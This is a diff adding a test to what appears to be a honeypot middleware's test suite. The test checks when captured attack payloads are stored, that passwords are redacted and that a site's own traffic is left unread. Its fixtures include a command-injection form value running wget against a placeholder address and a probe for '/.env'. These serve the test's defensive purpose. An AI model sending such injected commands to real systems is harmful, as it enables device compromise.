@@ -5,6 +5,8 @@ import assert from "node:assert/strict";
 import { gzipSync } from "node:zlib";
 import { DatabaseSync } from "node:sqlite";
 import { withLabyrinth } from "../src/index.js";
+import { applySite, bodySites } from "../src/sites-list.js";
+import { KEYS } from "../src/store.js";
 import { payloadOf } from "../src/cut.js";
 import { KINDS, kindIn } from "../src/attacks.js";
 import { CVES, explain } from "../src/explain.js";
@@ -241,6 +243,40 @@ test("on a real site nothing of what is sent is kept, not even at the traps that
   const [one] = await readPayloads(e);
   assert.match(one.text, /wget/);
   assert.doesNotMatch(JSON.stringify(one), /colour/);
+});
+
+test("where the owner wants it, what an attack contains is kept, and nothing the site answers itself is read", async () => {
+  const doc = applySite(null, { do: "bodies", host: "www.shop.example" }).doc;
+  assert.deepEqual([...bodySites(doc)], ["shop.example"]);
+  assert.deepEqual([...bodySites(applySite(doc, { do: "save", host: "shop.example", name: "A" }).doc)], ["shop.example"]);
+  assert.equal(bodySites(applySite(doc, { do: "nobodies", host: "shop.example" }).doc).size, 0);
+  assert.equal(bodySites({ v: 1, sites: [{ host: "shop.example", bodies: "yes" }] }).size, 0);
+  assert.equal(bodySites(applySite(null, { do: "minotaur", host: "shop.example" }).doc).size, 0, "a mode of its own");
+  forgetPayloads();
+  const kv = { get: async (key) => (key === KEYS.sites ? doc : null), put: async () => {} };
+  const e = env({ LABYRINTH_KV: kv });
+  await visit(ask("/.env", { headers: { "cf-connecting-ip": "203.0.113.9" } }), e);
+  const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
+  // Not what its own pages and webhooks send.
+  await visit(attack({ origin: "https://shop.example" }), e);
+  await visit(attack({ "stripe-signature": "t=1" }), e);
+  assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour/);
+  await visit(attack(), e);
+  const kept = JSON.stringify(await readPayloads(e));
+  assert.match(kept, /colour/);
+  assert.doesNotMatch(kept, /hunter2secret/);
+  // An address that is no trap stays the site's own business.
+  const before = (await readPayloads(e)).length;
+  await visit(post("/some/page", "x=;wget http://192.0.2.7/other"), e);
+  assert.equal((await readPayloads(e)).length, before);
+  // What the site answers is let go of unread.
+  let read = 0;
+  const request = attack();
+  const copy = request.clone.bind(request);
+  request.clone = () => Object.assign(copy(), { arrayBuffer: async () => (read++, new ArrayBuffer(0)) });
+  const own = withLabyrinth({ fetch: async () => new Response("mine") });
+  assert.equal(await (await own.fetch(request, e, { waitUntil() {} })).text(), "mine");
+  assert.equal(read, 0);
 });
 
 test("a flood of different payloads ends at the day's most, and a database that fails costs nothing", async () => {
